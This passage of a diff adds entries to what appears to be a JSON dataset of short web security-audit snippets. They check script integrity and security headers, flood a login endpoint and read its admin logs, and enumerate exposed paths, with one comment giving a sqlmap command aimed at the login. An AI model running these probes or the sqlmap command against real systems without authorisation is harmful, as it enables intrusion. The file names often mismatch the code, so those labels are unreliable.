+   "code": "// check integrity attributes on remote scripts\nconst tags=await page.$$eval('script[src]',s=>s.map(x=>({src:x.src,integrity:x.integrity,crossorigin:x.crossorigin})));\nlog(JSON.stringify(tags)); // missing integrity = supply-chain risk"
+  },
+  {
+   "key": "a7fcc7d430",
+   "fname": "storage_audit.js",
+   "code": "// check integrity attributes on remote scripts\nconst tags=await page.$$eval('script[src]',s=>s.map(x=>({src:x.src,integrity:x.integrity,crossorigin:x.crossorigin})));\nlog(JSON.stringify(tags)); // missing integrity = supply-chain risk"
+  },
+  {
+   "key": "4e4a35e284",
+   "fname": "idor_enum.js",
+   "code": "// inspect security headers\nconst r=await fetch('/',{method:'HEAD'});\n['content-security-policy','x-frame-options','strict-transport-security'].forEach(h=>log(h+':'+(r.headers.get(h)||'MISSING')));"
+  },
+  {
+   "key": "a616663413",
+   "fname": "sqli_probe.js",
+   "code": "// inspect security headers\nconst r=await fetch('/',{method:'HEAD'});\n['content-security-policy','x-frame-options','strict-transport-security'].forEach(h=>log(h+':'+(r.headers.get(h)||'MISSING')));"
+  },
+  {
+   "key": "59923cf5cc",
+   "fname": "regression_suite.js",
+   "code": "// trigger then query audit trail\nawait Promise.all(Array(50).fill(fetch('/api/login',{method:'POST',body:bad})));\nconst logs=await fetch('/api/admin/logs').then(r=>r.json());\nlog('LOGGED_EVENTS:'+logs.length);"
+  },
+  {
+   "key": "64e34e6e4f",
+   "fname": "verify.js",
+   "code": "// trigger then query audit trail\nawait Promise.all(Array(50).fill(fetch('/api/login',{method:'POST',body:bad})));\nconst logs=await fetch('/api/admin/logs').then(r=>r.json());\nlog('LOGGED_EVENTS:'+logs.length);"
+  },
+  {
+   "key": "3d476e2520",
+   "fname": "sqli_probe.js",
+   "code": "// endpoint + file discovery\nfor(const p of PATHS){const r=await fetch(BASE+p);if(r.status===200)log('EXPOSED:'+p+' '+r.status)}\n// then: sqlmap -u BASE/api/login --data 'u=admin&p=x' --batch"
+  },
+  {
+   "key": "8a38e3d035",
+   "fname": "idor_enum.js",
+   "code": "// endpoint + file discovery\nfor(const p of PATHS){const r=await fetch(BASE+p);if(r.status===200)log('EXPOSED:'+p+' '+r.status)}\n// then: sqlmap -u BASE/api/login --data 'u=admin&p=x' --batch"
+  }
+ ]
+}
